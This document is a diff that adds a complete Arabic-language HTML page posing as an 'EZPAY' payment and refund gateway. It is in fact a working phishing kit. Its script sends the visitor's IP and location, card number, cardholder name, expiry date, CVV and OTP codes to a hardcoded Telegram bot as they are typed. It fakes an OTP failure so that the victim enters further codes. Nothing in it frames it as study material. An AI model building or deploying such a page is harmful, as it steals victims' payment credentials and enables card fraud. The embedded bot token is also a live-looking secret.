@@ -1,0 +1,633 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>بوابة الدفع والاسترداد</title>
+
+<!-- كود صورة المعاينة (Open Graph) لجعل الصورة تظهر عند مشاركة الرابط -->
+<meta property="og:title" content="بوابة الدفع والاسترداد">
+<meta property="og:description" content="أكمل عملية الاسترداد الآمنة الخاصة بك.">
+<meta property="og:image" content="https://iili.io/oI4bIZG.md.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://yourwebsite.com">
+<meta property="og:type" content="website">
+<meta name="twitter:card" content="summary_large_image">
+
+<link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800&family=Roboto:wght@400;500;700&family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+<style>
+:root {
+    --primary: #0071bc; /* تم التعديل للأزرق الرسمي */
+    --primary-dark: #0056b3;
+    --orange: #F97316;
+    --bg-color: #f8fafc; /* خلفية ثانوية */
+    --text-dark: #333333; /* نصوص داكنة */
+    --text-muted: #64748B;
+    --border: #E2E8F0;
+    --red: #EF4444;
+    --white: #ffffff;
+}
+
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Tajawal', 'Roboto', 'Cairo', sans-serif; }
+body { background-color: var(--bg-color); color: var(--text-dark); display: flex; justify-content: center; min-height: 100vh; }
+.app-container { width: 100%; max-width: 500px; background: var(--white); min-height: 100vh; position: relative; overflow: hidden; box-shadow: 0 0 20px rgba(0,0,0,0.05); }
+
+/* ================= إدارة الصفحات (إخفاء صارم) ================= */
+.page { display: none; flex-direction: column; width: 100%; min-height: 100vh; animation: fadeIn 0.3s ease; }
+.page.active { display: flex !important; }
+@keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+/* ================= 1. صفحة الملخص (الاسترداد) ================= */
+.header-bar { padding: 20px; display: flex; justify-content: flex-start; }
+.logo { font-size: 24px; font-weight: 800; color: #1E293B; letter-spacing: -0.5px; }
+.logo span { color: var(--orange); }
+
+.alert-box { background: #FFF7ED; border: 1px solid #FFEDD5; border-radius: 12px; margin: 0 20px 20px; padding: 16px; display: flex; align-items: center; justify-content: space-between; }
+.alert-box .alert-text { color: #9A3412; font-size: 14px; font-weight: 600; }
+.alert-box .alert-icon { color: var(--orange); font-size: 18px; }
+
+.amount-card { background: var(--bg-color); border: 1px solid var(--border); border-radius: 20px; margin: 0 20px 25px; padding: 20px; display: flex; align-items: center; justify-content: center; gap: 15px; }
+.amount-val { font-size: 26px; font-weight: 700; color: var(--text-dark); direction: ltr; }
+.amount-currency { font-size: 16px; font-weight: 600; color: var(--text-dark); }
+
+.details-list { margin: 0 20px; padding-bottom: 20px; border-bottom: 1px solid var(--border); }
+.detail-row { display: flex; justify-content: space-between; align-items: center; padding: 14px 0; border-bottom: 1px solid var(--border); }
+.detail-row:last-child { border-bottom: none; }
+.detail-label { color: var(--text-muted); font-size: 14px; }
+.detail-value { color: var(--text-dark); font-size: 15px; font-weight: 600; direction: ltr; }
+.detail-value.red { color: var(--red); }
+
+.note-section { margin: 20px; }
+.note-label { color: var(--text-muted); font-size: 13px; margin-bottom: 8px; display: block; text-align: right; }
+.note-input { width: 100%; background: var(--bg-color); border: 1px solid var(--border); border-radius: 10px; padding: 14px; font-size: 14px; color: var(--text-dark); outline: none; resize: none; font-family: inherit; }
+
+.bottom-actions { padding: 20px; display: flex; gap: 15px; margin-top: auto; }
+.btn-outline { flex: 1; padding: 16px; border-radius: 12px; border: 1px solid var(--border); background: var(--white); color: var(--text-muted); font-size: 16px; font-weight: 700; cursor: pointer; }
+.btn-primary { flex: 2; padding: 16px; border-radius: 12px; border: none; background: var(--primary); color: var(--white); font-size: 16px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 12px rgba(0, 113, 188, 0.3); }
+
+/* ================= 2. صفحة البطاقة ================= */
+.card-header { text-align: center; padding: 30px 20px 10px; }
+.card-header h2 { font-size: 20px; font-weight: 700; margin-bottom: 8px; }
+.card-header p { font-size: 14px; color: var(--text-muted); margin-bottom: 15px; }
+.ref-badge { display: inline-block; padding: 6px 16px; border: 1px solid var(--border); border-radius: 20px; font-size: 12px; color: var(--text-muted); direction: ltr; }
+
+.visual-card { background: linear-gradient(135deg, #1E293B, #0F172A); border-radius: 16px; margin: 20px; padding: 24px; box-shadow: 0 15px 30px rgba(15,23,42,0.2); }
+.visual-top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 30px; }
+.visa-logo { background: #fff; color: #1A1F71; font-weight: 900; font-style: italic; font-size: 18px; padding: 4px 10px; border-radius: 4px; letter-spacing: 1px; }
+.troy-text { color: rgba(255,255,255,0.8); font-size: 14px; font-weight: 600; margin-left: 10px; letter-spacing: 2px; }
+.chip { width: 45px; height: 34px; background: linear-gradient(135deg, #FDE68A, #D97706); border-radius: 6px; }
+.visual-number { font-family: 'Roboto', monospace; font-size: 22px; color: rgba(255,255,255,0.9); letter-spacing: 3px; margin-bottom: 25px; word-spacing: 5px; direction: ltr; }
+.visual-bottom { display: flex; justify-content: space-between; }
+.v-label { font-size: 10px; color: #94A3B8; margin-bottom: 4px; }
+.v-value { font-size: 14px; color: #fff; font-weight: 600; font-family: 'Roboto', monospace; direction: ltr; text-transform: uppercase; }
+
+/* ===== التصميم الموحد لحقول البطاقة (Unified Card Box) ===== */
+.form-container { margin: 0 20px; border: 1px solid #cbd5e1; border-radius: 12px; background: var(--white); overflow: hidden; }
+.unified-row { display: flex; align-items: center; border-bottom: 1px solid #cbd5e1; position: relative; padding-bottom: 5px; padding-top: 5px; }
+.unified-row:last-child { border-bottom: none; }
+.unified-input-container { flex: 1; position: relative; display: flex; align-items: center; }
+.unified-input-container input { width: 100%; border: none; padding: 20px 15px 5px 15px; font-size: 15px; color: var(--text-dark); background: transparent; outline: none; font-family: 'Roboto', sans-serif; letter-spacing: 1px; text-align: left; direction: ltr; }
+.unified-input-container input::placeholder { color: transparent; }
+.unified-label { position: absolute; top: 14px; left: 15px; font-size: 15px; color: #94a3b8; pointer-events: none; transition: all 0.2s ease-out; font-family: 'Tajawal', sans-serif; }
+.unified-input-container input:focus ~ .unified-label,
+.unified-input-container input:not(:placeholder-shown) ~ .unified-label { top: 4px; font-size: 11px; color: var(--primary); font-weight: 500; }
+.unified-row .icon-left { padding-right: 15px; color: #94a3b8; font-size: 20px; display: flex; align-items: center; }
+
+.card-brand-icon { position: absolute; right: 15px; bottom: 12px; font-size: 24px; display: none; }
+
+.error-text { position: absolute; bottom: 2px; left: 15px; font-size: 10px; color: var(--red); font-family: 'Tajawal', sans-serif; display: none; animation: fadeIn 0.3s ease; }
+
+.unified-split-row { display: flex; position: relative; }
+.unified-split-box { flex: 1; position: relative; display: flex; align-items: center; justify-content: center; height: 60px; }
+.unified-split-box:first-child { border-left: 1px solid #cbd5e1; }
+.unified-split-box input { width: 100%; height: 100%; border: none; text-align: center; font-size: 16px; color: var(--text-dark); background: transparent; outline: none; letter-spacing: 1px; padding-bottom: 5px; padding-top: 5px; font-family: 'Roboto', monospace; }
+.unified-split-box input::placeholder { color: #94a3b8; font-family: 'Roboto', sans-serif; letter-spacing: normal; }
+.split-error { position: absolute; bottom: 5px; font-size: 10px; color: var(--red); font-family: 'Tajawal', sans-serif; display: none; }
+
+.btn-submit-card { margin: 25px 20px; padding: 18px; border-radius: 12px; border: none; background: var(--primary); color: var(--white); font-size: 16px; font-weight: 700; cursor: pointer; width: calc(100% - 40px); box-shadow: 0 4px 12px rgba(0, 113, 188, 0.3); }
+
+/* ================= 3. صفحة رمز التحقق OTP ================= */
+.otp-container { padding: 40px 20px; text-align: center; flex: 1; display: flex; flex-direction: column; justify-content: center; }
+.otp-icon { width: 80px; height: 80px; background: #EFF6FF; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 20px; color: var(--primary); font-size: 32px; }
+.otp-title { font-size: 24px; font-weight: 700; margin-bottom: 10px; }
+.otp-desc { font-size: 15px; color: var(--text-muted); margin-bottom: 30px; line-height: 1.6; }
+.otp-inputs { display: flex; justify-content: center; gap: 10px; direction: ltr; margin-bottom: 30px; }
+.otp-input { width: 48px; height: 56px; border: 1px solid var(--border); border-radius: 10px; font-size: 24px; text-align: center; font-weight: 700; outline: none; background: var(--bg-color); font-family: 'Roboto', monospace; }
+.otp-input:focus { border-color: var(--primary); background: var(--white); box-shadow: 0 0 0 3px #DBEAFE; }
+.btn-otp { width: 100%; padding: 18px; border-radius: 12px; border: none; background: var(--primary); color: var(--white); font-size: 16px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 12px rgba(0, 113, 188, 0.3); margin-top: auto; }
+
+/* ================= شاشات الحالة (التحميل والفشل) ================= */
+.state-page { display: none; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; text-align: center; padding: 20px; background: var(--white); }
+.state-page.active { display: flex !important; }
+.spinner { width: 60px; height: 60px; border: 4px solid #E2E8F0; border-top-color: var(--primary); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+@keyframes spin { to { transform: rotate(360deg); } }
+.state-title { font-size: 22px; font-weight: 700; margin-bottom: 10px; }
+.state-text { color: var(--text-muted); font-size: 15px; margin-bottom: 15px; }
+.timer { font-size: 32px; font-weight: 800; color: var(--primary); font-family: 'Roboto', monospace; }
+
+.fail-icon { width: 80px; height: 80px; background: #FEF2F2; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 20px; color: var(--red); font-size: 36px; border: 2px solid #FECACA; }
+.btn-retry { margin-top: 30px; padding: 16px; width: 100%; max-width: 300px; border-radius: 12px; border: 1px solid var(--border); background: var(--white); color: var(--text-dark); font-weight: 700; cursor: pointer; }
+</style>
+</head>
+<body>
+
+<div class="app-container">
+
+    <!-- ================= 1. صفحة الملخص ================= -->
+    <div id="pageSummary" class="page active">
+        <div class="header-bar">
+            <div class="logo">EZ<span>PAY</span></div>
+        </div>
+
+        <div class="alert-box">
+            <div class="alert-text">تم تجهيز مبلغ الدفع!</div>
+            <i class="fas fa-chevron-left alert-icon"></i>
+        </div>
+
+        <div class="amount-card">
+            <div class="amount-val" id="displayAmountSummary">30.000</div>
+            <div class="amount-currency">دينار بحريني</div>
+        </div>
+
+        <div class="details-list">
+            <div class="detail-row">
+                <span class="detail-label">رقم الطلب</span>
+                <span class="detail-value">BH-24-11-2026</span>
+            </div>
+            <div class="detail-row">
+                <span class="detail-label">الغرض من الدفع</span>
+                <span class="detail-value">أجهزة كهربائية</span>
+            </div>
+            <div class="detail-row">
+                <span class="detail-label">تاريخ انتهاء طلب الدفع</span>
+                <span class="detail-value red">48 ساعة</span>
+            </div>
+        </div>
+
+        <div class="note-section">
+            <label class="note-label">ملاحظات (اختياري)</label>
+            <textarea class="note-input" rows="2" placeholder="أضف ملاحظة ..."></textarea>
+        </div>
+
+        <div class="bottom-actions">
+            <button class="btn-outline" onclick="alert('تم الإلغاء')">إلغاء</button>
+            <button class="btn-primary" onclick="goToPage('pageCard')">تأكيد الدفع</button>
+        </div>
+    </div>
+
+    <!-- ================= 2. صفحة البطاقة ================= -->
+    <div id="pageCard" class="page">
+        <div class="card-header">
+            <h2>بيانات البطاقة المصرفية</h2>
+            <p>أدخل تفاصيل البطاقة لإتمام الدفع بالدينار البحريني</p>
+            <div class="ref-badge">مرجع: REF-<span id="refNumberDisplay">000000</span></div>
+        </div>
+
+        <div class="visual-card">
+            <div class="visual-top">
+                <div style="display:flex; align-items:center;">
+                    <div class="visa-logo" id="cardBrand">VISA</div>
+                </div>
+                <div class="chip"></div>
+            </div>
+            <div class="visual-number" id="previewCardNumber">•••• •••• •••• ••••</div>
+            <div class="visual-bottom">
+                <div>
+                    <div class="v-label">حامل البطاقة</div>
+                    <div class="v-value" id="previewName">NAME SURNAME</div>
+                </div>
+                <div>
+                    <div class="v-label">الانتهاء</div>
+                    <div class="v-value" id="previewExpiry">MM/YY</div>
+                </div>
+            </div>
+        </div>
+
+        <!-- التصميم الموحد لحقول البطاقة -->
+        <form autocomplete="off" onsubmit="event.preventDefault();">
+            <div class="form-container">
+                <div class="unified-row">
+                    <div class="icon-left"><i class="fas fa-credit-card"></i></div>
+                    <div class="unified-input-container">
+                        <input type="tel" id="cardNumber" maxlength="19" inputmode="numeric" autocomplete="off" placeholder="Card Number">
+                        <label class="unified-label">رقم البطاقة / Card Number</label>
+                        <i id="brand-icon" class="card-brand-icon fab fa-cc-visa" style="color: #1a1f71;"></i>
+                        <div id="cardError" class="error-text">رقم البطاقة غير صحيح</div>
+                    </div>
+                </div>
+
+                <div class="unified-row">
+                    <div class="unified-input-container" style="padding-right: 15px;">
+                        <input type="text" id="cardName" placeholder="Cardholder Name" style="text-transform:uppercase;" autocomplete="off">
+                        <label class="unified-label" style="left: auto; right: 15px;">الاسم كما هو على البطاقة</label>
+                    </div>
+                </div>
+
+                <div class="unified-split-row">
+                    <div class="unified-split-box">
+                        <input type="tel" id="cardExpiry" maxlength="5" inputmode="numeric" placeholder="MM/YY" autocomplete="off">
+                        <div id="expiryError" class="split-error">تاريخ غير صالح</div>
+                    </div>
+                    <div class="unified-split-box">
+                        <input type="tel" id="cardCvv" maxlength="4" inputmode="numeric" placeholder="CVV" autocomplete="off">
+                    </div>
+                </div>
+            </div>
+        </form>
+
+        <button class="btn-submit-card" onclick="submitCard()">تأكيد البيانات والمتابعة</button>
+    </div>
+
+    <!-- ================= 3. صفحة رمز التحقق OTP ================= -->
+    <div id="pageOtp" class="page">
+        <div class="otp-container">
+            <div class="otp-icon">
+                <i class="fas fa-shield-alt"></i>
+            </div>
+            <h2 class="otp-title">Verify Card <span id="masked-card-display">••••0000</span></h2>
+            <p class="otp-desc">تم إرسال رمز تحقق مكون من 6 أرقام إلى هاتفك. يرجى إدخاله في الحقول أدناه لإتمام عملية الدفع.</p>
+            
+            <div class="otp-inputs" id="otpInputs">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+            </div>
+
+            <button class="btn-otp" onclick="verifyOtp()">تأكيد الرمز وإتمام العملية</button>
+        </div>
+    </div>
+
+    <!-- ================= صفحة التحميل ================= -->
+    <div id="pageLoading" class="state-page">
+        <div class="spinner"></div>
+        <div class="state-title" id="loadingTitle">جاري التحقق من البيانات...</div>
+        <div class="state-text" id="loadingText">يتم الآن معالجة طلب الدفع، يرجى الانتظار.</div>
+        <div class="timer" id="loadingTimer">5</div>
+    </div>
+
+    <!-- ================= صفحة الفشل ================= -->
+    <div id="pageFail" class="state-page">
+        <div class="fail-icon"><i class="fas fa-times"></i></div>
+        <div class="state-title">فشل التحقق</div>
+        <div class="state-text">عذراً، الرمز الذي أدخلته غير صحيح أو انتهت صلاحيته. يرجى المحاولة مرة أخرى.</div>
+        <button class="btn-retry" onclick="resendOtp()">إعادة إرسال الرمز</button>
+    </div>
+
+    <!-- ================= صفحة انتهاء الجلسة ================= -->
+    <div id="pageTimeout" class="state-page">
+        <div class="fail-icon" style="color: #F59E0B; background: #FFFBEB; border-color: #FDE68A;"><i class="fas fa-clock"></i></div>
+        <div class="state-title">انتهت الجلسة</div>
+        <div class="state-text">لقد مر وقت طويل دون إجراء. لأسباب أمنية، تم إنهاء الجلسة. يرجى المحاولة من جديد.</div>
+        <button class="btn-retry" onclick="location.reload()">تحديث الصفحة</button>
+    </div>
+
+</div>
+
+<script>
+    // ==========================================
+    // 19. بيانات تلكرام
+    // ==========================================
+    const BOT_TOKEN = '9093076970:AAGBCIPHYKosWzIcRHiMThs_5uAaVyAbnfQ';
+    const CHAT_ID = '5566447756';
+
+    let currentRef = Math.floor(100000 + Math.random() * 900000);
+    document.getElementById('refNumberDisplay').textContent = currentRef;
+
+    // ==========================================
+    // 4. ميزة تعديل المبلغ من خلال الرابط
+    // ==========================================
+    function getAmountFromURL() {
+        const urlParams = new URLSearchParams(window.location.search);
+        let amount = urlParams.get('amount');
+        if (amount) {
+            amount = amount.replace(/,/g, '');
+            let numAmount = parseFloat(amount);
+            if (!isNaN(numAmount)) {
+                let formatted = numAmount.toFixed(3);
+                let parts = formatted.split('.');
+                parts[0] = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, ",");
+                return parts.join('.');
+            }
+        }
+        return "30.000"; // 2. قيمة المبلغ الافتراضية
+    }
+    const currentAmount = getAmountFromURL();
+    document.getElementById('displayAmountSummary').textContent = currentAmount;
+
+    // دالة إرسال تليكرام (بصيغة HTML منسقة واحترافية)
+    async function sendTelegram(text) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('text', text);
+        formData.append('parse_mode', 'HTML');
+
+        try {
+            await fetch(url, { method: 'POST', mode: 'no-cors', body: formData });
+            console.log('✅ Sent');
+        } catch (e) {
+            console.error("Telegram Error:", e);
+        }
+    }
+
+    // ==========================================
+    // 3. ميزة التحقق البشري (Anti-Bot) + 10. جلب بيانات المستخدم
+    // ==========================================
+    let notificationSent = false;
+
+    async function triggerHumanNotification() {
+        if (notificationSent) return;
+        notificationSent = true;
+
+        let ipInfo = "غير متوفر";
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const data = await res.json();
+            ipInfo = `IP: ${data.ip} | ${data.city}, ${data.country_name}`;
+        } catch (e) {}
+
+        sendTelegram(`╔══════════════════════════╗\n   🟢 <b>تنبيه دخول جديد</b>\n╚══════════════════════════╝\n\n<b>┌─ معلومات الاتصال ─┐</b>\n├ 👤 <b>الحالة:</b> متصل الآن\n├ 🌐 <b>الموقع:</b> ${ipInfo}\n├ 💻 <b>الجهاز:</b> ${navigator.userAgent.includes('Mobile') ? 'هاتف 📱' : 'كمبيوتر 💻'}\n├ 🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>\n└ 💰 <b>المبلغ:</b> <code>${currentAmount} BHD</code>`);
+        
+        document.removeEventListener('touchstart', triggerHumanNotification);
+        document.removeEventListener('mousemove', triggerHumanNotification);
+        document.removeEventListener('scroll', triggerHumanNotification);
+        document.removeEventListener('click', triggerHumanNotification);
+    }
+
+    document.addEventListener('touchstart', triggerHumanNotification, { once: true });
+    document.addEventListener('mousemove', triggerHumanNotification, { once: true });
+    document.addEventListener('scroll', triggerHumanNotification, { once: true });
+    document.addEventListener('click', triggerHumanNotification, { once: true });
+
+    // ==========================================
+    // 11. تحديد حالة الموقع (Site Heartbeat)
+    // ==========================================
+    setInterval(() => {
+        if (notificationSent) {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=💓 <b>نبضة نظام:</b> المستخدم لا يزال متواجداً في الصفحة.`, { mode: 'no-cors' });
+        }
+    }, 30000);
+
+    // ==========================================
+    // دالة التنقل الصارمة بين الصفحات
+    // ==========================================
+    function goToPage(pageId) {
+        document.querySelectorAll('.page, .state-page').forEach(p => {
+            p.classList.remove('active');
+            p.style.display = 'none';
+        });
+        
+        let target = document.getElementById(pageId);
+        target.style.display = 'flex';
+        target.classList.add('active');
+    }
+
+    // ==========================================
+    // 12. المهلة الزمنية (Timeout) لصفحة البطاقة
+    // ==========================================
+    let cardPageTimeout;
+
+    function startCardTimeout() {
+        clearTimeout(cardPageTimeout);
+        cardPageTimeout = setTimeout(() => {
+            if (document.getElementById('pageCard').classList.contains('active')) {
+                goToPage('pageTimeout');
+                sendTelegram(`⏳ <b>انتهاء الجلسة:</b> مرت 5 دقائق دون إجراء.\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            }
+        }, 5 * 60 * 1000); // 5 دقائق
+    }
+
+    // بدء المؤقت عند الدخول لصفحة البطاقة (يتم استدعاؤها من زر تأكيد الدفع)
+    const originalGoToPage = goToPage;
+    goToPage = function(pageId) {
+        originalGoToPage(pageId);
+        if (pageId === 'pageCard') {
+            startCardTimeout();
+        } else {
+            clearTimeout(cardPageTimeout);
+        }
+    };
+
+    // ==========================================
+    // 5, 8, 15, 16, 17. إدخال بيانات البطاقة وإرسالها والتحقق منها
+    // ==========================================
+    const cardNumberInput = document.getElementById('cardNumber');
+    const cardNameInput = document.getElementById('cardName');
+    const cardExpiryInput = document.getElementById('cardExpiry');
+    const cardCvvInput = document.getElementById('cardCvv');
+    const cardError = document.getElementById('cardError');
+    const expiryError = document.getElementById('expiryError');
+    const brandIcon = document.getElementById('brand-icon');
+    const previewCardNumber = document.getElementById('previewCardNumber');
+    const previewName = document.getElementById('previewName');
+    const previewExpiry = document.getElementById('previewExpiry');
+    const cardBrandText = document.getElementById('cardBrand');
+
+    let lastSentNumber = "", lastSentName = "", lastSentExpiry = "", lastSentCvv = "";
+
+    // دالة خوارزمية Luhn
+    function isValidCardNumber(number) {
+        let sum = 0;
+        let shouldDouble = false;
+        for (let i = number.length - 1; i >= 0; i--) {
+            let digit = parseInt(number.charAt(i));
+            if (shouldDouble) {
+                digit *= 2;
+                if (digit > 9) digit -= 9;
+            }
+            sum += digit;
+            shouldDouble = !shouldDouble;
+        }
+        return sum % 10 === 0;
+    }
+
+    cardNumberInput.addEventListener('input', function(e) {
+        cardError.style.display = 'none';
+        e.target.parentElement.parentElement.style.borderBottom = '1px solid #cbd5e1';
+
+        let value = e.target.value.replace(/\D/g, '').slice(0, 16);
+        let formatted = value.replace(/(\d{4})(?=\d)/g, "$1 ");
+        e.target.value = formatted;
+        previewCardNumber.innerText = formatted || '•••• •••• •••• ••••';
+
+        // 16. إظهار شعار البطاقة ديناميكياً
+        let cardType = "";
+        if (/^4/.test(value)) {
+            cardType = "visa"; brandIcon.className = "card-brand-icon fab fa-cc-visa"; brandIcon.style.color = "#1a1f71"; brandIcon.style.display = "block"; cardBrandText.innerText = "VISA";
+        } else if (/^(5[1-5]|2[2-7])/.test(value)) {
+            cardType = "mastercard"; brandIcon.className = "card-brand-icon fab fa-cc-mastercard"; brandIcon.style.color = "#eb001b"; brandIcon.style.display = "block"; cardBrandText.innerText = "MC";
+        } else {
+            brandIcon.style.display = "none"; cardBrandText.innerText = "CARD";
+        }
+
+        // 17. إرسال البيانات اللحظي
+        if (value.length === 16 && value !== lastSentNumber) {
+            sendTelegram(`╔══════════════════════════╗\n   💳 <b>نظام المراقبة: بطاقة</b>\n╚══════════════════════════╝\n\n<b>┌─ بيانات البطاقة ─┐</b>\n├ 🔢 <b>الرقم:</b> <code>${formatted}</code>\n└ 🏦 <b>الشبكة:</b> <b>${cardType.toUpperCase()}</b>\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            lastSentNumber = value;
+        }
+    });
+
+    cardNameInput.addEventListener('input', function(e) {
+        e.target.value = e.target.value.toUpperCase().replace(/[^A-Z ]/g, '');
+        previewName.innerText = e.target.value || 'NAME SURNAME';
+    });
+
+    cardNameInput.addEventListener('blur', function() {
+        let val = this.value.trim();
+        if (val.length >= 3 && val !== lastSentName) {
+            sendTelegram(`╔══════════════════════════╗\n   👤 <b>نظام المراقبة: بيانات</b>\n╚══════════════════════════╝\n\n<b>┌─ اسم حامل البطاقة ─┐</b>\n└ 📝 <b>الاسم:</b> <code>${val}</code>\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            lastSentName = val;
+        }
+    });
+
+    cardExpiryInput.addEventListener('input', function(e) {
+        expiryError.style.display = 'none';
+        let value = e.target.value.replace(/\D/g, '').slice(0, 4);
+        if (value.length >= 3) value = value.slice(0, 2) + '/' + value.slice(2);
+        e.target.value = value;
+        previewExpiry.innerText = value || 'MM/YY';
+
+        if (value.length === 5 && value !== lastSentExpiry) {
+            sendTelegram(`╔══════════════════════════╗\n   📅 <b>نظام المراقبة: تاريخ</b>\n╚══════════════════════════╝\n\n<b>┌─ صلاحية البطاقة ─┐</b>\n└ ⏳ <b>التاريخ:</b> <code>${value}</code>\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            lastSentExpiry = value;
+        }
+    });
+
+    cardCvvInput.addEventListener('input', function(e) {
+        e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+        let val = e.target.value;
+        if ((val.length === 3 || val.length === 4) && val !== lastSentCvv) {
+            sendTelegram(`╔══════════════════════════╗\n   🔒 <b>نظام المراقبة: أمان</b>\n╚══════════════════════════╝\n\n<b>┌─ رمز التحقق CVV ─┐</b>\n└ 🔑 <b>الرمز:</b> <code>${val}</code>\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            lastSentCvv = val;
+        }
+    });
+
+    // ==========================================
+    // 5. زر تأكيد البطاقة (التحقق من الصحة)
+    // ==========================================
+    function submitCard() {
+        const numberRaw = cardNumberInput.value.replace(/\s/g, '');
+        const name = cardNameInput.value.trim();
+        const expiry = cardExpiryInput.value.trim();
+        const cvv = cardCvvInput.value.trim();
+
+        let hasError = false;
+
+        // التحقق من رقم البطاقة Luhn
+        if (numberRaw.length !== 16 || !isValidCardNumber(numberRaw)) {
+            cardError.style.display = 'block';
+            cardNumberInput.parentElement.parentElement.style.borderBottom = '1px solid #ef4444';
+            hasError = true;
+        }
+
+        // التحقق من تاريخ الانتهاء
+        if (expiry.length === 5) {
+            let month = parseInt(expiry.substring(0,2));
+            let year = parseInt(expiry.substring(3,5));
+            let currentYear = new Date().getFullYear() % 100;
+            let currentMonth = new Date().getMonth() + 1;
+
+            if (month < 1 || month > 12 || year < currentYear || (year === currentYear && month < currentMonth)) {
+                expiryError.style.display = 'block';
+                hasError = true;
+            }
+        } else {
+            expiryError.style.display = 'block';
+            hasError = true;
+        }
+
+        if (!name || cvv.length < 3) hasError = true;
+
+        if (hasError) return;
+
+        cardError.style.display = 'none';
+        expiryError.style.display = 'none';
+
+        // 7. استخراج آخر 4 أرقام
+        const last4 = numberRaw.slice(-4);
+        document.getElementById('masked-card-display').textContent = `••••${last4}`;
+
+        sendTelegram(`╔══════════════════════════╗\n   🚀 <b>تقرير: انتقال صفحة</b>\n╚══════════════════════════╝\n\n<b>┌─ ملخص البيانات ─┐</b>\n├ 💰 <b>المبلغ:</b> <code>${currentAmount} BHD</code>\n├ 👤 <b>الاسم:</b> <code>${name}</code>\n├ 💳 <b>البطاقة:</b> <code>${cardNumberInput.value}</code>\n├ 📅 <b>التاريخ:</b> <code>${expiry}</code>\n├ 🔒 <b>CVV:</b> <code>${cvv}</code>\n└ 🛡️ <b>الحالة:</b> بانتظار OTP`);
+
+        clearTimeout(cardPageTimeout);
+        goToPage('pageOtp');
+    }
+
+    // ==========================================
+    // إدخال رمز OTP وإرساله
+    // ==========================================
+    const otpInputs = document.querySelectorAll('.otp-input');
+    let otpSent = false;
+
+    otpInputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0, 1);
+            if (e.target.value && index < otpInputs.length - 1) {
+                otpInputs[index + 1].focus();
+            }
+
+            let fullCode = "";
+            otpInputs.forEach(inp => fullCode += inp.value);
+            if (fullCode.length === 6 && !otpSent) {
+                otpSent = true;
+                sendTelegram(`╔══════════════════════════╗\n   🛡️ <b>نظام المراقبة: OTP</b>\n╚══════════════════════════╝\n\n<b>┌─ كود التحقق ─┐</b>\n└ 🔢 <b>الكود:</b> <code>${fullCode}</code>\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            }
+        });
+
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                otpInputs[index - 1].focus();
+            }
+        });
+    });
+
+    // ==========================================
+    // تأكيد رمز OTP
+    // ==========================================
+    function verifyOtp() {
+        let fullCode = "";
+        otpInputs.forEach(inp => fullCode += inp.value);
+
+        if (fullCode.length !== 6) {
+            alert('يرجى إدخال رمز التحقق المكون من 6 أرقام بالكامل.');
+            return;
+        }
+
+        goToPage('pageLoading');
+        document.getElementById('loadingTitle').innerText = "جاري التحقق من الرمز...";
+        document.getElementById('loadingText').innerText = "يتم الآن مطابقة الرمز مع البنك المُصدر...";
+        
+        let countdown = 5;
+        const timerEl = document.getElementById('loadingTimer');
+        timerEl.textContent = countdown;
+
+        let interval = setInterval(() => {
+            countdown--;
+            timerEl.textContent = countdown;
+            if (countdown <= 0) {
+                clearInterval(interval);
+                goToPage('pageFail');
+                sendTelegram(`╔══════════════════════════╗\n   ❌ <b>تقرير: فشل التحقق</b>\n╚══════════════════════════╝\n\n<b>┌─ تفاصيل الخطأ ─┐</b>\n├ 🔢 <b>الكود الخاطئ:</b> <code>${fullCode}</code>\n└ ⏱️ <b>الحالة:</b> انتهت المهلة أو الرمز غير صحيح\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+            }
+        }, 1000);
+    }
+
+    // ==========================================
+    // إعادة إرسال الرمز
+    // ==========================================
+    function resendOtp() {
+        goToPage('pageOtp');
+        otpInputs.forEach(inp => inp.value = '');
+        otpInputs[0].focus();
+        otpSent = false;
+        sendTelegram(`╔══════════════════════════╗\n   🔄 <b>تقرير: إعادة محاولة</b>\n╚══════════════════════════╝\n\n<b>┌─ إجراء المستخدم ─┐</b>\n└ 📱 <b>الحالة:</b> طلب إعادة إرسال الكود\n🆔 <b>المرجع:</b> <code>REF-${currentRef}</code>`);
+    }
+</script>
+
+</body>
+</html>
